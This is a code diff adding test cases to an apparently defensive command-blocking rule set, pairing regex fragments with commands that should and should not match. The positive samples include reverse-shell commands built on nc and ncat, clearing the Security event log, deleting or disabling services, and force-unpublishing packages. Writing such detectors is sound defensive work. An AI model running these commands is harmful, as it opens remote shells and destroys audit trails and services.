@@ -223,6 +223,41 @@ const CASES: RuleCase[] = [
     positive: ['az group delete -n rg --yes'],
     negative: ['az group show -n rg', 'az vm list'],
   },
+  {
+    ruleFragment: 'sc(?:\\.exe)?\\s+delete',
+    positive: ['sc delete MyService', 'sc.exe delete MyService'],
+    negative: ['sc query MyService', 'sc.exe query MyService'],
+  },
+  {
+    ruleFragment: 'systemctl\\s+(?:disable|mask)',
+    positive: ['systemctl disable nginx', 'systemctl mask nginx'],
+    negative: ['systemctl status nginx', 'systemctl list-units'],
+  },
+  {
+    ruleFragment: 'wevtutil(?:\\.exe)?\\s+cl',
+    positive: ['wevtutil cl Security'],
+    negative: ['wevtutil qe Security /c:1'],
+  },
+  {
+    ruleFragment: 'killall\\b',
+    positive: ['killall -9 node'],
+    negative: ['killall -0 node', 'killall node'],
+  },
+  {
+    ruleFragment: 'npm\\s+(?:publish|unpublish)',
+    positive: ['npm publish', 'npm unpublish my-pkg --force'],
+    negative: ['npm view react version', 'npm pack --dry-run'],
+  },
+  {
+    ruleFragment: 'cargo\\s+publish',
+    positive: ['cargo publish'],
+    negative: ['cargo build', 'cargo test'],
+  },
+  {
+    ruleFragment: '(?:nc|ncat|netcat)',
+    positive: ['nc -e cmd.exe 192.0.2.1 4444', 'ncat -e /bin/sh host 4444'],
+    negative: ['nc -z host 443', 'nc -l 8080'],
+  },
 ];
 
 test('R3: 每条规则 positive 样例必须命中（防过窄漏拦）', () => {
